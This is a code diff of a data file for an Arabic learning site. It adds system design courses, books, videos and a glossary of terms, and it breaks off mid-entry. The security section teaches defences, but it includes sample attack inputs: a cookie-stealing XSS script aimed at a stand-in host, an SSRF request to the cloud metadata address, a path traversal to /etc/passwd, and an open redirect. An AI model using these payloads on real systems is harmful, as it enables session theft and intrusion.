+      { name: 'Hussein Nasser', ar: false, logo: 'https://yt3.googleusercontent.com/wdZxAigelIgebOT-NlWwVnvOijYuHttaa5jSpCuxlYajSEbfp75dVPSItmer-6jCrKACKChheAE=s128-c-k-c0x00ffffff-no-rj', links: [{ p: 'يوتيوب', u: 'https://www.youtube.com/@hnasr' }], desc: 'هندسة الباك إند بعمق: قواعد بيانات، شبكات، بروتوكولات، وشرح معماري طويل ومفصّل.' },
+      { name: 'Arpit Bhayani', ar: false, logo: 'https://yt3.googleusercontent.com/abhyrAwt7ikXKLWA_Vhy_k0JxwVFWL1yv8N9zWwaCL9pgfMMH0B1W-1TVxNVnEGGU_52Ndtf=s128-c-k-c0x00ffffff-no-rj', links: [{ p: 'يوتيوب', u: 'https://www.youtube.com/@AsliEngineering' }], desc: 'تفكيك أنظمة حقيقية (Redis، Kafka، DynamoDB) من جوه: ليه اتصممت كده وإيه تمنها.' }
     ]
   };
 
@@ -6934,7 +7249,7 @@ https://api.example.com/v1
   /* ============================================================
      التجميع + توليد IDs ثابتة للخطوات
      ============================================================ */
-  const FIELDS = [programming, cyber, ai, networks, vibe, ml, ctf, backend, apidesign, devops, seo].concat(professions);
+  const FIELDS = [programming, cyber, ai, networks, vibe, ml, ctf, backend, apidesign, sysdesign, devops, seo].concat(professions);
   /* --- 7 مجالات جديدة: اللغات، القانون، التصوير، التسويق الرقمي، الكتابة، الطيران، الخياطة --- */
   const NEW_FIELDS = [
  {
@@ -8754,6 +9069,31 @@ https://api.example.com/v1
 
   Object.assign(ICONS, NEW_ICONS);
   Object.assign(TEMPLATES, NEW_TEMPLATES);
+
+  /* كورسات وكتب تصميم الأنظمة — بتتحط هنا لأن FIELDS.forEach بيقرا من COURSES و BOOKS */
+  COURSES['sysdesign'] = [
+      { name: 'System Design بالعربي — من الصفر لملايين المستخدمين', provider: 'Ahmed Elemam', url: 'https://www.youtube.com/@ahmdelemam', price: 'مجاني', cert: false, group: 'عربي', note: 'سلسلة فيديوهات عربية بتبني نظام من سيرفر واحد لحد ملايين المستخدمين، ومعاها حلقات Tech Podcast عن مقابلات System Design.' },
+      { name: 'System Design Interview بالعربي', provider: 'Tech Podcast بالعربي', url: 'https://www.youtube.com/watch?v=DauMd--SyaY', price: 'مجاني', cert: false, group: 'عربي', note: 'حلقة كاملة عن إزاي بتتم المقابلة وإيه اللي بيتقيس فيها.' },
+      { name: 'System Design fundamentals', provider: 'Tech Podcast بالعربي', url: 'https://www.youtube.com/watch?v=hxBMAIbAb-c', price: 'مجاني', cert: false, group: 'عربي', note: 'حلقة تأسيسية بالعربي في تصميم الأنظمة، كويسة كبداية قبل المسار.' },
+      { name: 'دورة تصميم الأنظمة للمبتدئين', provider: 'Abd AbuGhazaleh — منصة معارف', url: 'https://www.m3aarf.com/certificate/28185/system-design-%D9%84%D9%84%D9%85%D8%A8%D8%AA%D8%AF%D8%A6%D9%8A%D9%86-video', price: 'راجع الموقع', cert: false, group: 'عربي', note: 'دورة فيديو عربية لتصميم الأنظمة للمبتدئين على منصة معارف.' },
+      { name: 'موازنة الحمل باستخدام HAProxy', provider: 'أكاديمية حسوب', url: 'https://academy.hsoub.com/devops/servers/%D9%85%D9%82%D8%AF%D9%91%D9%85%D8%A9-%D8%A5%D9%84%D9%89-haproxy-%D9%88%D9%85%D8%A8%D8%A7%D8%AF%D8%A6-%D9%85%D9%88%D8%A7%D8%B2%D9%86%D8%A9-%D8%A7%D9%84%D8%AD%D9%85%D9%84-load-balancing-r41/', price: 'مجاني', cert: false, group: 'عربي', note: 'شرح عربي عملي لمبادئ موازنة الحمل وإعداد HAProxy.' },
+      { name: 'System Design Course — APIs, Databases, Caching, CDNs, Load Balancing', provider: 'freeCodeCamp', url: 'https://www.youtube.com/watch?v=C842vFY5kRo', price: 'مجاني', cert: false, group: 'إنجليزي', note: 'كورس كامل بالإنجليزي بيغطي المكوّنات الأساسية اللي أي نظام كبير بيمر بيها.' },
+      { name: 'System Design Concepts Course and Interview Prep', provider: 'freeCodeCamp', url: 'https://www.youtube.com/watch?v=F2FmTdLtb_4', price: 'مجاني', cert: false, group: 'إنجليزي', note: 'شرح المفاهيم الأساسية + تحضير لمقابلات System Design.' },
+      { name: 'System Design Primer', provider: 'GitHub — Donne Martin', url: 'https://github.com/donnemartin/system-design-primer', price: 'مجاني · مفتوح المصدر', cert: false, group: 'إنجليزي', note: 'أشهر مرجع مجاني: شرح + بطاقات مراجعة + أسئلة مقابلات مع حلول.' },
+      { name: 'System Design 101', provider: 'ByteByteGo — GitHub', url: 'https://github.com/ByteByteGoHq/system-design-101', price: 'مجاني · مفتوح المصدر', cert: false, group: 'إنجليزي', note: 'شرح بالمخططات لكل مفهوم: قواعد بيانات، كاش، طوابير، ومقاييس.' },
+      { name: 'Grokking Modern System Design Interview', provider: 'Educative', url: 'https://www.educative.io/courses/grokking-modern-system-design-interview-for-engineers-managers', price: 'مدفوع', cert: true, group: 'إنجليزي', note: 'كورس مدفوع منظم لمقابلات System Design، فيه كيس ستاديز كاملة.' },
+      { name: 'Grokking the System Design Interview', provider: 'DesignGurus', url: 'https://www.designgurus.io/course/grokking-the-system-design-interview', price: 'مدفوع', cert: true, group: 'إنجليزي', note: 'منهج مقابلات: مفاهيم + كيس ستاديز خطوة بخطوة.' },
+      { name: 'MIT 6.5840 — Distributed Systems', provider: 'MIT', url: 'https://pdos.csail.mit.edu/6.5840/', price: 'مجاني', cert: false, group: 'إنجليزي', note: 'كورس جامعي كامل في الأنظمة الموزعة: محاضرات ومعامل ومشاريع (Raft و KV store).' }
+    ];
+  BOOKS['sysdesign'] = [
+      { title: 'Designing Data-Intensive Applications', author: 'Martin Kleppmann', note: 'المرجع اللي بيشرح الأساس الحقيقي: التخزين، النسخ، التقسيم، الاتساق، والمعاملات الموزعة. مش كتاب مقابلات، ده الكتاب اللي بيفضل معاك سنين.', url: 'https://dataintensive.net/' },
+      { title: 'System Design Interview — An Insider Guide', author: 'Alex Xu', note: 'منهج مقابلات عملي: أسئلة شائعة بمخططات وخطوات حل. (مدفوع)', url: 'https://www.systemdesigninterview.com/' },
+      { title: 'Understanding Distributed Systems', author: 'Roberto Vitillo', note: 'شرح مرتب للأنظمة الموزعة من الشبكة للاتساق، بلغة مبسطة ومن غير حشو.', url: 'https://understandingdistributed.systems/' },
+      { title: 'Site Reliability Engineering', author: 'Google', note: 'كتاب مجاني أونلاين: إزاي جوجل بتشغّل أنظمة ضخمة — SLO، تنبيهات، وتعامل مع الأعطال.', url: 'https://sre.google/sre-book/table-of-contents/' },
+      { title: 'Release It!', author: 'Michael Nygard', note: 'أنماط الفشل الحقيقية في الإنتاج: timeouts، circuit breaker، bulkhead — وإزاي تمنعها قبل ما تحصل.', url: 'https://pragprog.com/titles/mnee2/release-it-second-edition/' },
+      { title: 'AWS Builders Library', author: 'AWS', note: 'مقالات هندسية قصيرة عن timeouts، retries، backoff، وidempotency من ناس بيشغلوا أنظمة بحجم AWS.', url: 'https://aws.amazon.com/builders-library/' },
+      { title: 'High Scalability', author: 'Todd Hoff', note: 'أرشيف معماريات شركات حقيقية: إيه اللي استخدموه وإيه اللي اتعلموه من الفشل.', url: 'https://highscalability.com/' }
+    ];
 
   FIELDS.forEach(field => {
     (field.phases || []).forEach((phase, pi) => {
@@ -17268,6 +17608,69 @@ https://api.example.com/v1
     }
   };
 
+  /* ===== فيديوهات عربية (٩ ديسمبر ٢٠٢٦) =====
+     كل فيديو هنا اتفتح واتأكد من القناة والمدة والمحتوى قبل ما يتحط.
+     featured = أول فيديو يبدأ بيه المجال، و step.video = فيديو جوه الخطوة. */
+  (function () {
+    function getField(id) { return FIELDS.filter(function (f) { return f.id === id; })[0]; }
+    function getPhase(f, startsWith) {
+      return f ? (f.phases || []).filter(function (p) { return p.title.indexOf(startsWith) === 0; })[0] : null;
+    }
+    function getStep(ph, title) {
+      return ph ? (ph.steps || []).filter(function (s) { return s.title === title; })[0] : null;
+    }
+
+    /* ١ و٢) المهارات الناعمة: بودكاست المهارات الحياتية أول فيديو في المجال،
+       وفيديو «تعلم كيف تتعلم» جوه خطوة التركيز (الخطوة نفسها بتتكلم عن كورس Learning How to Learn). */
+    var soft = getField('softskills');
+    if (soft) {
+      soft.featured = { id: 'CdtqrZwPDVw', title: 'كيف تكتسب المهارات الحياتية | بودكاست مربع', channel: 'إذاعة ثمانية' };
+      var focusStep = getStep(getPhase(soft, 'إدارة الوقت'), 'التركيز العميق والجلسات');
+      if (focusStep) {
+        focusStep.video = { id: '7nmKtI7fEmU', title: 'ملخص أهم كورس حضرته في حياتي : تعلم كيف تتعلم!', channel: 'دروس أونلاين' };
+      }
+    }
+
+    /* ٣) هندسة البرومبت: الكورس العربي الكامل أول فيديو يبدأ بيه المجال. */
+    var promptField = getField('prompt');
+    if (promptField) {
+      promptField.featured = { id: 'VPw6Cyurx2I', title: 'كورس هندسة البرومبت الكامل من الصفر للاحتراف | Prompt Engineering Crash Course', channel: 'Mohamed Salah' };
+    }
+
+    /* ٤) الطالب: كورس محو الأمية المالية جوه مادة الثقافة المالية (الخطوة الأولى: المادة في سطور). */
+    var studentField = getField('student');
+    if (studentField) {
+      var moneyStep = getStep(getPhase(studentField, 'الثقافة المالية'), 'المادة في سطور');
+      if (moneyStep) {
+        moneyStep.video = { id: 'MgfPStoR69g', title: 'اول كورس محو امية مالية في الوطن العربي — كل ما لم تتعلم في المدرسة عن المال', channel: 'Wael El-Selouky' };
+      }
+
+      /* ٥) المنح الدراسية: مادة عامة زيادة جوه مجال الطالب (زي الجيولوجيا والفلك)،
+         عشان فيديو المنح يبقى ليه مكان طبيعي بدل ما يتحط في مادة مالهاش علاقة. */
+      var hasScholar = (studentField.phases || []).some(function (p) { return p.title.indexOf('المنح الدراسية') === 0; });
+      if (!hasScholar) {
+        var pi = studentField.phases.length;
+        var scholarTitle = 'المنح الدراسية — مجال عام';
+        studentField.phases.push({
+          title: scholarTitle,
+          note: 'مش مقرر بكالوريا: الصفحة دي لكل طالب بيفكر يقدّم على منحة دراسية، وتبدأ من الأساس — يعني إيه منحة، وأنواعها، وأخطاء المتقدمين.',
+          steps: [{
+            title: 'دليل المنح من الصفر: أنواع المنح وأخطاء المتقدمين',
+            desc: 'قبل ما تدوّر على منحة بعينها، ابدأ من الأساس: يعني إيه منحة دراسية، وإيه أنواعها، وإيه الأخطاء الشائعة اللي بتخلي متقدمين ملفهم كويس يترفضوا. الفيديو ٥ دقايق بالعربي، ومفيد كأول خطوة قبل التقديم على أي منحة.',
+            time: '٥ دقايق',
+            links: [{ name: 'قناة It\'s Malak Hatem على يوتيوب', url: 'https://www.youtube.com/@itsmalakhatem' }],
+            video: { id: 'ZyqUPNyjmt8', title: 'دليلك الكامل للمنح الدراسية من الصفر | أنواع المنح وأخطاء المتقدمين', channel: 'It\'s Malak Hatem' },
+            id: 'student:' + pi + ':0',
+            fieldId: 'student',
+            phaseTitle: scholarTitle,
+            phaseIndex: pi,
+            order: pi * 100
+          }]
+        });
+      }
+    }
+  })();
+
   window.VOLTHUB_DATA = {
     summaries: SUMMARIES,
     playbook: PLAYBOOK,
@@ -20201,3 +20604,485 @@ window.VOLTHUB_DATA.library = {
     ]
   }
 };
+
+
+
+/* ===== قاموس مصطلحات تصميم الأنظمة (System Design) =====
+   بيتضاف على D.summaries فيتبني في تبويب «مصطلحات» جوه المجال.
+   كل مصطلح: شرح مبسط + مثال عملي. */
+(function () {
+  var D = window.VOLTHUB_DATA;
+  if (!D || !D.summaries) return;
+
+  /* P(المصطلح، الترجمة، الشرح، المثال) */
+  var P = function (t, en, x, ex) {
+    return { t: t, en: en, blocks: [{ t: 'p', x: x }, { t: 'note', x: 'مثال: ' + ex }] };
+  };
+
+  D.summaries.sysdesign = [
+    {
+      id: 'net',
+      name: 'أساسيات الشبكة والويب',
+      sub: 'الطلب بيمشي إزاي، والبروتوكولات والحالات اللي بتشوفها كل يوم',
+      parts: [
+        {
+          n: 1,
+          title: 'الاتصال والبروتوكولات',
+          panels: [
+            P('HTTPS / TLS', 'تشفير الاتصال',
+              'HTTPS هو HTTP فوق TLS: الاتصال بيتشفّر ويتم التأكد من هوية السيرفر بالشهادة، فأي حد في النص مايقدرش يقرأ أو يعدّل البيانات. TLS هو البروتوكول اللي بيعمل المصافحة (handshake) وبيتفق على مفتاح التشفير.',
+              'موقع من غير HTTPS = الباسورد والكوكيز بيمشوا نص صريح على الشبكة، وأي واي فاي عام يقدر يشوفهم.'),
+            P('Reverse Proxies', 'بروكسي عكسي',
+              'سيرفر بيقف قدام تطبيقك ويستقبل الطلبات بدل منه، وبعدها يوصّلها للتطبيق. بيستخدم في إنهاء TLS، الضغط، الكاش، تحديد المعدل، وتوزيع الحمل. Nginx و HAProxy أشهر أمثلة.',
+              'الزائر بيكلم Nginx على 443، وNginx بيبعت الطلب للتطبيق على 3000 جوه الشبكة الداخلية.'),
+            P('API Gateways', 'بوابة الـ API',
+              'نقطة دخول واحدة قدام مجموعة خدمات: بتعمل المصادقة، تحديد المعدل، التوجيه لكل خدمة، واللوجات والتتبّع — بدل ما كل خدمة تعيد تنفيذ الحاجات دي.',
+              'كل طلبات الموبايل بتروح للبوابة، وهي اللي توجّه /users لخدمة المستخدمين و/orders لخدمة الطلبات.'),
+            P('CDNs', 'شبكة توصيل المحتوى',
+              'شبكة سيرفرات موزّعة جغرافيًا بتحتفظ بنسخ من الملفات الثابتة (صور، CSS، JS، فيديو) قريبة من المستخدم، فبتقلل زمن الوصول والحمل على السيرفر الأصلي.',
+              'صورة على CDN بتتقدم من سيرفر في أوروبا لمستخدم في أوروبا بدل ما تروح للسيرفر الأصلي في أمريكا.'),
+            P('Webhooks', 'إشعارات فورية',
+              'بدل ما تسأل خدمة كل شوية «حصل حاجة؟»، الخدمة بتنبّهك بطلب HTTP على رابط عندك لما الحدث يحصل. عكس الـ polling.',
+              'بوابة الدفع بتبعت POST على /webhook/payment لما العملية تتأكد، فبتحدّث حالة الطلب في الداتابيز.')
+          ]
+        },
+        {
+          n: 2,
+          title: 'HTTP والأخطاء والتوثيق',
+          panels: [
+            P('HTTP Status Codes', 'أكواد حالة HTTP',
+              'الرقم اللي بيرجع مع كل رد بيقول نوع النتيجة: 2xx نجاح، 3xx تحويل، 4xx المشكلة من العميل، 5xx المشكلة من السيرفر. استخدام الكود الصح بيخلي الفرونت والمراقبة يتعاملوا صح.',
+              '201 بعد إنشاء مورد، 400 مدخلات غلط، 401 مش مسجل دخول، 403 مش مسموح، 404 مش موجود، 409 تعارض، 429 طلبات كتير، 500 خطأ سيرفر.'),
+            P('Error Handling', 'معالجة الأخطاء',
+              'الأخطاء المتوقعة (مدخلات غلط، مورد مش موجود) بترجع رد واضح برسالة مفهومة، والأخطاء غير المتوقعة بتتسجل بالتفاصيل وترجع 500 من غير ما تفشي تفاصيل داخلية. وياريت شكل موحد للأخطاء.',
+              'كل الأخطاء بترجع `{ error: { code, message } }`، والسيرفر بيسجل `requestId` مع الخطأ عشان تتابعه.'),
+            P('Reading Error Messages', 'قراءة رسائل الخطأ',
+              'اقرأ الرسالة من أولها: نوع الخطأ، الملف والسطر، وسبب الجذر (root cause). الرسالة غالبًا فيها الحل، والتسرّع في التعديل من غير قراءتها بيضيّع وقت أكتر.',
+              '`Cannot read properties of undefined (reading map)` معناها إن المتغير اللي بتعمل عليه map قيمته undefined، مش إن map بايظة.'),
+            P('API Versioning', 'إصدارات الـ API',
+              'لما تغيّر شكل الـ API بشكل يكسر العملاء الحاليين، بتنزّل نسخة جديدة (v2) وتسيب القديمة شغالة فترة. النسخ ممكن في المسار أو في الهيدر.',
+              '`/api/v1/orders` فضل زي ما هو، والـ v2 فيه حقول جديدة، والعملاء بينتقلوا تدريجيًا.'),
+            P('API Documentation', 'توثيق الـ API',
+              'وصف مكتوب لكل endpoint: المدخلات، الردود، الأخطاء، والمصادقة. مع OpenAPI/Swagger بيتولد منه توثيق تفاعلي وعملاء (SDKs) واختبارات.',
+              'ملف OpenAPI بيوصف /orders، ومنه Swagger UI بيعرض الصفحة اللي أي حد يجرب منها الطلبات.'),
+            P('Semantic Versioning', 'ترقيم الإصدارات',
+              'شكل موحد لأرقام النسخ: MAJOR.MINOR.PATCH. زيادة MAJOR = تغيير كاسر، MINOR = ميزة جديدة متوافقة، PATCH = إصلاح.',
+              'من 1.4.2 لـ 1.5.0 ميزة جديدة متوافقة، ومن 1.5.0 لـ 2.0.0 تغيير كاسر محتاج ترحيل.'),
+            P('Character Encoding', 'ترميز الحروف',
+              'الكمبيوتر بيخزن أرقام، والترميز (UTF-8) هو اللي بيحوّل الحروف لأرقام والعكس. اختلاف الترميز بين الحفظ والعرض بيطلّع رموز غريبة (مشكلة الحروف العربية المشهورة).',
+              'داتابيز بـ latin1 وموقع بيقرأ UTF-8 = «مرحبا» بتظهر «Ù…Ø±ØØ¨Ø§». الحل توحيد UTF-8 في كل الطبقات.'),
+            P('Time Zones', 'المناطق الزمنية',
+              'خزّن الأوقات بـ UTC واعرضها بتوقيت المستخدم. الاعتماد على توقيت السيرفر بيبوّظ المواعيد والتقارير، خصوصًا مع التوقيت الصيفي.',
+              'حجز الساعة 7 مساءً بتوقيت القاهرة بيتخزن `17:00Z`، والمستخدم في لندن بيشوفه 5 مساءً بتوقيته.')
+          ]
+        },
+        {
+          n: 3,
+          title: 'الجلسة وحالة التطبيق',
+          panels: [
+            P('Session Management', 'إدارة الجلسة',
+              'بعد تسجيل الدخول لازم السيرفر يعرف مين بيكلمه في الطلبات الجاية. يا إما session id في كوكي والتخزين على السيرفر (Redis)، يا إما توكن موقّع (JWT) بيتحقق منه في كل طلب.',
+              'كوكي `sid` مع `HttpOnly` و`Secure` و`SameSite=Lax`، والجلسة نفسها في Redis بمدة صلاحية.'),
+            P('Stateless vs Stateful', 'بدون حالة',
+              'خدمة stateless مابتخزّنش بيانات العميل في الذاكرة، فأي نسخة تقدر تخدم أي طلب، وده اللي بيخلي التوسع الأفقي سهل. الحالة بتتخزن في Redis أو الداتابيز.',
+              'لو الجلسة في ذاكرة السيرفر، فتح سيرفر تاني بيخلي المستخدم يطلع مسجل خروج كل مرة.')
+          ]
+        }
+      ]
+    },
+    {
+      id: 'sec',
+      name: 'الأمان',
+      sub: 'مين بيدخل، إيه المسموح له، وأشهر الثغرات اللي بتخلي النظام مكشوف',
+      parts: [
+        {
+          n: 1,
+          title: 'المصادقة والهوية',
+          panels: [
+            P('Authentication', 'المصادقة',
+              'الإجابة على «مين إنت»: باسورد، OTP، passkey، أو مزوّد خارجي. نتيجتها جلسة أو توكن بيستخدمه العميل بعد كده.',
+              'تسجيل دخول بالإيميل والباسورد، وبعدها السيرفر بيرجع توكن وصول قصير العمر.'),
+            P('Authorization', 'الصلاحيات',
+              'الإجابة على «إيه المسموح لك تعمله» بعد ما نعرف مين إنت. بتنفّذ بقواعد زي RBAC (أدوار) أو ABAC (سمات)، ولازم تتفحص في السيرفر مش في الواجهة.',
+              'مستخدم عادي بيقرأ فواتيره، والمحاسب بيقرأ فواتير كل العملاء، والأدمن بس اللي بيحذف.'),
+            P('Two-Factor Authentication', 'التحقق بخطوتين',
+              'عامل تاني غير الباسورد: كود من تطبيق، رسالة، أو مفتاح أمان. بيحمي الحساب حتى لو الباسورد اتسرّب.',
+              'باسورد صح + كود 6 أرقام من تطبيق المصادقة قبل ما الجلسة تتفتح.'),
+            P('Passkeys', 'مفاتيح المرور',
+              'بديل للباسورد مبني على WebAuthn: الجهاز بيحتفظ بمفتاح خاص ومفيش باسورد يتسرّب، والدخول بيكون ببصمة أو وجه أو PIN الجهاز.',
+              'تسجيل دخول ببصمة الإصبع من غير كتابة أي باسورد، والمفتاح مربوط بالموقع نفسه.'),
+            P('Magic Links', 'روابط الدخول',
+              'بدل الباسورد، الموقع بيبعت رابط فيه توكن مؤقت على الإيميل، والضغط عليه بيسجل الدخول. لازم التوكن يبقى قصير العمر ومستخدم مرة واحدة.',
+              'رابط زي `/login?token=...` صالح 10 دقايق وبيتلغي أول ما يتستخدم.'),
+            P('Single Sign-On (SSO)', 'الدخول الموحّد',
+              'دخول واحد لحساب الشركة بيفتح كل الأنظمة عبر مزوّد هوية (IdP) باستخدام SAML أو OpenID Connect. بيقلل الحسابات المتفرقة ويسهّل الإيقاف.',
+              'الموظف بيدخل بحساب الشركة مرة، ويفتح لوحة التقارير وأداة الدعم من غير تسجيل دخول تاني.'),
+            P('Password Reset Flows', 'استعادة كلمة المرور',
+              'توكن عشوائي قصير العمر بيتبعت على وسيلة متحقق منها، وبيتلغي بعد الاستخدام. الرسالة لازم ماتقولش هل الإيميل موجود أصلًا (تجنّب كشف الحسابات).',
+              'طلب استعادة بيبعت رابط صالح 15 دقيقة، والرد دايمًا «لو الإيميل موجود هيوصلك رابط» بنفس الشكل.'),
+            P('Brute Force Protection', 'الحماية من التخمين',
+              'حد لعدد المحاولات لكل حساب وIP، مع تأخير متزايد أو CAPTCHA. بيوقف محاولات تخمين الباسورد الآلية.',
+              'بعد 5 محاولات فاشلة من نفس الـ IP، الطلبات بتتأخر أو تتحول لاختبار تحقق.'),
+            P('Account Lockout', 'قفل الحساب',
+              'قفل مؤقت للحساب بعد محاولات فاشلة كتير. لازم يتعمل بحذر لأن حد يقدر يستغله ويقفل حساب غيره (lockout DoS).',
+              'قفل 15 دقيقة بعد 10 محاولات، مع إشعار للمستخدم وإمكانية فتح بالبريد.'),
+            P('Principle of Least Privilege', 'أقل صلاحية',
+              'كل حساب أو خدمة تاخد أقل صلاحيات محتاجة لشغلها وبس. لو حصل اختراق، الضرر بيبقى محدود.',
+              'خدمة قراءة التقارير بتاخد صلاحية قراءة بس، مش صلاحية مالك الداتابيز.')
+          ]
+        },
+        {
+          n: 2,
+          title: 'الإعدادات والمدخلات',
+          panels: [
+            P('Secrets Management', 'إدارة المفاتيح',
+              'مفاتيح الـ API وكلمات سر الداتابيز متتخزنش في الكود أو الريبو. تتخزن في متغيرات بيئة أو vault (زي HashiCorp Vault أو AWS Secrets Manager) مع تدوير دوري للمفاتيح.',
+              'مفتاح Stripe في `.env` مش مرفوع على Git، وبيتقري وقت التشغيل من بيئة السيرفر.'),
+            P('Input Validation', 'التحقق من المدخلات',
+              'كل مدخل بيتفحص قبل الاستخدام: النوع، الطول، النطاق، والصيغة. الفحص في السيرفر إجباري، وفحص الواجهة راحة للمستخدم بس.',
+              'حقل العمر لازم رقم صحيح بين 13 و120، وأي حاجة تانية بترجع 400 برسالة واضحة.'),
+            P('Data Validation on the Server', 'التحقق في السيرفر',
+              'أي حد يقدر يبعت طلب مباشر للسيرفر ويتخطى الواجهة، فالتحقق في الفرونت مش حماية. السيرفر هو آخر خط دفاع ولازم يتحقق من كل حاجة بنفسه.',
+              'فورم بيقبل إيميل بس، لكن طلب API مباشر بإيميل غلط لازم يترفض في السيرفر.')
+          ]
+        },
+        {
+          n: 3,
+          title: 'ثغرات الويب',
+          panels: [
+            P('SQL Injection', 'حقن SQL',
+              'مدخلات المستخدم بتتحط جوه استعلام SQL كأنها كود، فيقدر يغيّر الاستعلام نفسه. الحل الوحيد الصح: استعلامات مُعدّة مسبقًا (prepared statements) مع تمرير القيم كمعاملات.',
+              'بدل `"SELECT * FROM users WHERE email = \'" + email + "\'"` استخدم `WHERE email = ?` ومرّر القيمة لوحدها.'),
+            P('XSS (Cross-Site Scripting)', 'حقن سكربت',
+              'كود JavaScript من المستخدم بيتنفذ في متصفح مستخدم تاني، فيقدر يسرق الجلسة أو يعمل أفعال باسمه. الحل: تهريب (escaping) لكل المخرجات، وCSP كخط دفاع تاني.',
+              'تعليق فيه `<script>fetch("//evil?c="+document.cookie)</script>` لازم يظهر كنص، مش يتنفذ.'),
+            P('CSRF', 'تزوير الطلب عبر المواقع',
+              'موقع تاني بيخلي متصفح المستخدم يبعت طلب مكتوب على موقعك وهو مسجل دخول. الحل: توكن CSRF في الفورم + كوكي `SameSite` + تحقق من Origin.',
+              'صفحة خبيثة فيها فورم مخفي بيبعت تحويل بنكي، لكن الطلب بيرفض لأن توكن CSRF مش موجود.'),
+            P('SSRF', 'تزوير الطلب من السيرفر',
+              'بتخلي السيرفر نفسه يطلب عنوان تحدده إنت، فتقدر توصل لخدمات داخلية مش مكشوفة للنت. الحل: قايمة نطاقات مسموحة ومنع العناوين الداخلية (localhost و10.x و169.254).',
+              'باراميتر `?url=` بياخد `http://169.254.169.254/latest/meta-data` — لازم يترفض.'),
+            P('IDOR', 'وصول لموارد الغير',
+              'تغيير المعرّف في الرابط بيوصّلك لبيانات مستخدم تاني، لأن السيرفر بيتحقق من الدخول بس مش من الملكية. الحل: فحص إن المورد ملك المستخدم الحالي في كل طلب.',
+              '`/invoices/1001` لعميل، و`/invoices/1002` بيفتح فاتورة عميل تاني لو مفيش فحص ملكية.'),
+            P('Open Redirects', 'التحويل المفتوح',
+              'باراميتر بيرجّع المستخدم لأي رابط خارجي، وبيتستخدم في التصيّد لأنه رابطك الحقيقي. الحل: مسارات داخلية بس أو قايمة نطاقات مسموحة.',
+              '`/login?next=https://evil.com` لازم يترفض أو يتحول لمسار داخلي.'),
+            P('Path Traversal', 'الخروج من المسار',
+              'استخدام `../` في اسم ملف للخروج من المجلد المسموح وقراءة ملفات النظام. الحل: تطبيع المسار (normalize) والتأكد إنه جوه المجلد المسموح، وأسماء ملفات مولّدة.',
+              '`?file=../../etc/passwd` — بيتطبق عليه فحص المسار ويرجع 400.'),
+            P('Command Injection', 'حقن أوامر',
+              'مدخلات المستخدم بتوصل لأمر نظام (shell) فبتتنفذ كأمر. الحل: تجنّب الـ shell، وتمرير القيم كوسائط، والتحقق من الصيغة.',
+              'بدل `exec("convert " + name)` استخدم دالة بتمرر اسم الملف كوسيط واحد.'),
+            P('Mass Assignment', 'تخصيص جماعي',
+              'قبول كل حقول الريكوست وتحديثها في الموديل مباشرة، فيقدر المستخدم يبعت `is_admin: true`. الحل: قايمة حقول مسموحة (whitelist) لكل عملية.',
+              'تحديث الملف الشخصي بياخد الاسم والصورة بس، وأي حقل تاني بيترفض.'),
+            P('Clickjacking', 'اختطاف النقر',
+              'موقع خبيث بيحط صفحتك في iframe شفاف فوق زرار، والمستخدم يفتكره زرار تاني. الحل: هيدر `X-Frame-Options: DENY` أو `Content-Security-Policy: frame-ancestors`.',
+              'صفحة الدفع بترفض تتحمل جوه iframe من نطاق تاني.'),
+            P('File Upload Security', 'أمان رفع الملفات',
+              'رفع الملفات مدخل خطير: نوع مزيف، ملف تنفيذي، أو حجم ضخم. الحل: فحص النوع الحقيقي والحجم، تخزين خارج مجلد الموقع أو على object storage، وأسماء مولّدة.',
+              'صورة JPEG بس بحد أقصى 5 ميجا، وتتخزن على S3 برابط موقّع مش في مجلد public.'),
+            P('Dependency Vulnerabilities', 'ثغرات المكتبات',
+              'معظم الكود بتاعك مكتبات، ولو مكتبة فيها ثغرة معروفة فأنت مكشوف. الحل: تتبع الإصدارات، أداة فحص (npm audit / Dependabot)، وتحديث منتظم.',
+              'مكتبة قديمة فيها ثغرة RCE — التحديث لإصدار آمن بيقفل الثغرة من غير ما تكتب كود.')
+          ]
+        },
+        {
+          n: 4,
+          title: 'حماية المتصفح والخصوصية',
+          panels: [
+            P('Content Security Policy', 'سياسة أمان المحتوى',
+              'هيدر بيحدد المصادر المسموح لها تحمّل سكربتات وصور وستايلات، فبيقلل أثر XSS لو حصل. الأفضل تشتغل بـ nonce أو hash للسكربتات.',
+              '`default-src \'self\'; script-src \'self\'` بيمنع أي سكربت من نطاق خارجي.'),
+            P('Security Headers', 'هيدرات الحماية',
+              'مجموعة هيدرات بترفع مستوى الحماية: `Strict-Transport-Security` (HTTPS إجباري)، `X-Content-Type-Options: nosniff`، `Referrer-Policy`، `Permissions-Policy`.',
+              'HSTS لمدة سنة بيمنع المتصفح من فتح الموقع على HTTP خالص.'),
+            P('Data Privacy (GDPR)', 'خصوصية البيانات',
+              'قانون حماية بيانات في الاتحاد الأوروبي: أساس قانوني للمعالجة، شفافية، حق الوصول والتصحيح والحذف، وتقييد الاحتفاظ، وإبلاغ عن الاختراق. يطبّق على أي خدمة بتخدم مستخدمين هناك.',
+              'طلب «احذف حسابي» لازم ينفّذ فعليًا خلال المدة القانونية، مع توثيق العملية.')
+          ]
+        }
+      ]
+    },
+    {
+      id: 'db',
+      name: 'قواعد البيانات',
+      sub: 'الفهرسة والتوصيلات والنسخ الاحتياطي، والحوادث اللي بتتكرر في كل مشروع',
+      parts: [
+        {
+          n: 1,
+          title: 'الفهارس والأداء',
+          panels: [
+            P('Database Indexing', 'الفهرسة',
+              'الفهرس هيكل إضافي بيخلي البحث بالعمود سريع بدل ما يمر على كل الصفوف (full scan). بياخد مساحة وبيبّطئ الكتابة شوية، فبتضيفه على الأعمدة اللي بتستعملها في WHERE وJOIN وORDER BY.',
+              'جدول عليه مليون مستخدم: البحث بـ `WHERE email = ?` من غير فهرس ثواني، ومع فهرس milliseconds.'),
+            P('N+1 Queries', 'مشكلة الاستعلامات المتكررة',
+              'لما تجيب قايمة من 100 صف وتعمل لكل صف استعلام لوحده، فتبقى 101 استعلام بدل 2. الحل: join أو استعلام واحد بـ `IN` أو تحميل مسبق (eager loading).',
+              'عرض 50 أوردر وكل أوردر بيجيب بيانات عميله لوحده = 51 رحلة للداتابيز بدل 2.'),
+            P('Connection Pooling', 'تجميع الاتصالات',
+              'فتح اتصال داتابيز جديد عملية تقيلة، فالـ pool بيحتفظ بعدد اتصالات جاهزة ويعيد استخدامها. حجم الـ pool بيتظبط على عدد الـ connections اللي الداتابيز بتستحملها.',
+              '200 طلب في الثانية على pool بـ 20 اتصال، بدل 200 اتصال جديد كل ثانية.'),
+            P('Read Replicas', 'نسخ القراءة',
